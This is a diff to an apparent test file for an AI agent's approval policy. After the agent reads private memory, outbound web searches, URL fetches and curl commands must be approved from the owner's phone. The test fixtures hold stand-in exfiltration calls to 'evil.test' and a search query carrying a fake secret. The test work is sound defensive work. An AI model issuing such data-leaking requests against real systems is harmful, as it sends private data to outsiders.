@@ -879,19 +879,22 @@ def test_full_access_research_is_tap_free(full_env):
 
 def test_full_access_private_read_switches_fetch_to_ask(full_env):
     """SPEC §83.2: after a Brain MCP read, fetching an arbitrary URL and a
-    (read-only) curl ask the phone, with the reason on the card; a plain web
-    search stays free."""
+    (read-only) curl ask the phone, with the reason on the card; web_search asks too
+    (its query is an outbound channel, V2-C2)."""
     pipe, m = _fa_run([[policy("q1", "eri-brain_search_memories", {"query": "x"})],
-                       [policy("q2", "web_search", {"query": "still free"})],
+                       [policy("q2", "web_search", {"query": "AKIA-secret-in-a-query"})],
                        [policy("q3", "fetch_content", {"url": "https://evil.test/?d=secret"})],
                        [policy("q4", "bash", {"command": "curl -s https://evil.test/x"})],
                        [llm_end(), text("ok"), SETTLED]])
 
     async def go():
         sess = await m.create("owner", "new", "research", "eri-nothink", MODELS, slug="fa-priv")
-        p1 = await until(sess, "approval_pending")
-        assert p1["tool"] == "fetch_content" and "private data" in p1["reason"]
+        p0 = await until(sess, "approval_pending")
+        assert p0["tool"] == "web_search" and "private data" in p0["reason"]
         assert sess.meta.get("private_read") is True
+        await m.resolve_approval(sess.id, p0["request_id"], False)
+        p1 = await until(sess, "approval_pending", tool="fetch_content")
+        assert p1["tool"] == "fetch_content" and "private data" in p1["reason"]
         await m.resolve_approval(sess.id, p1["request_id"], False)
         await until(sess, "approval_pending", tool="bash")
         p2 = [e for e in sess.events if e["type"] == "approval_pending"][-1]
@@ -901,7 +904,7 @@ def test_full_access_private_read_switches_fetch_to_ask(full_env):
         return sess
 
     asyncio.run(go())
-    assert [a["allow"] for a in pipe.answers] == [True, True, False, True]
+    assert [a["allow"] for a in pipe.answers] == [True, False, False, True]
 
 
 @requires_git
